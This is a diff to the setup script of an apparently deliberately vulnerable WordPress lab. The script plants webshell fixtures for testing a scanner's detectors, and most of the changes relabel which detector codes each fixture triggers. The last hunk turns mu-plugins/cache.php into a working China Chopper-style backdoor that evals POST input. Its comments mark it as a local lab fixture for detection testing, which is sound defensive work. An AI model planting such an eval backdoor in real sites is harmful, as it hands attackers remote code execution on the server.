@@ -106,21 +106,21 @@ mkdir -p "/var/www/html/wp-content/uploads/${YEAR}/04"
 # Create mu-plugins directory (not present by default in WordPress)
 mkdir -p /var/www/html/wp-content/mu-plugins
 
-# ── Fixture: shell.php — triggers KnownPathsDetector (PC-WSH-001)
+# ── Fixture: shell.php — any .php in uploads/ is reported as PC-WSH-100 (fast and deep)
 cat > /var/www/html/wp-content/uploads/shell.php << 'EOF'
 <?php
 // DVWP test fixture — generic shell name
 echo "DVWP webshell fixture";
 EOF
 
-# ── Fixture: c99.php — triggers ResponseFingerprintDetector c99shell (PC-WSH-200)
+# ── Fixture: c99.php — reported as PC-WSH-100 (fast and deep), not by the c99shell fingerprint
 cat > /var/www/html/wp-content/uploads/c99.php << 'EOF'
 <?php
 // DVWP test fixture — c99shell family fingerprint
 echo "c99shell v1.0 test fixture";
 EOF
 
-# ── Fixture: wso.php — triggers ResponseFingerprintDetector wso_filesman (PC-WSH-200)
+# ── Fixture: wso.php — reported as PC-WSH-100 (fast and deep), not by the WSO fingerprint
 cat > /var/www/html/wp-content/uploads/wso.php << 'EOF'
 <?php
 // DVWP test fixture — WSO/FilesMan family fingerprint
@@ -131,26 +131,30 @@ echo '<input type="hidden" name="charset" value="UTF-8">';
 echo '</form>';
 EOF
 
-# ── Fixture: 1.php — triggers ResponseFingerprintDetector china_chopper (PC-WSH-200)
-# PHP outputs 0 bytes (no echo) — matches china_chopper empty-body fingerprint
+# ── Fixture: 1.php — reported as PC-WSH-100 (fast and deep), not by the china_chopper fingerprint
+# PHP outputs 0 bytes (no echo)
 cat > /var/www/html/wp-content/uploads/1.php << 'EOF'
 <?php
 // DVWP test fixture — china_chopper fingerprint (empty response body)
 EOF
 
-# ── Fixture: image.php in dated subdir — triggers UploadsPhpDetector (PC-WSH-100)
+# ── Fixture: image.php in dated subdir — reported as PC-WSH-100 (fast and deep)
 cat > "/var/www/html/wp-content/uploads/${YEAR}/04/image.php" << 'EOF'
 <?php
 // DVWP test fixture — PHP in dated uploads subdirectory
 echo "DVWP uploads subdir fixture";
 EOF
 
-# ── Fixture: cache.php in mu-plugins — triggers MuPluginsDetector (PC-WSH-150)
+# ── Fixture: cache.php in mu-plugins — China Chopper-style backdoor, triggers MuPluginsDetector (PC-WSH-150, --deep only)
+# DELIBERATELY VULNERABLE local lab fixture: evals attacker-supplied code. NEVER expose this lab to the internet.
+# It is auto-loaded on every WordPress request, so it acts only when the file itself is requested;
+# prints nothing on GET and evals $_POST['password'] (what the POST nonce probe proves).
 cat > /var/www/html/wp-content/mu-plugins/cache.php << 'EOF'
 <?php
-// DVWP test fixture — mu-plugins backdoor simulation
-// Must-Use plugins load on every request and are hidden from admin panel
-echo "DVWP mu-plugins fixture";
+// DVWP test fixture — deliberately vulnerable China Chopper-style backdoor (local lab only)
+if (basename($_SERVER['SCRIPT_FILENAME'] ?? '') === 'cache.php' && isset($_POST['password'])) {
+    eval($_POST['password']);
+}
 EOF
 
 echo ""
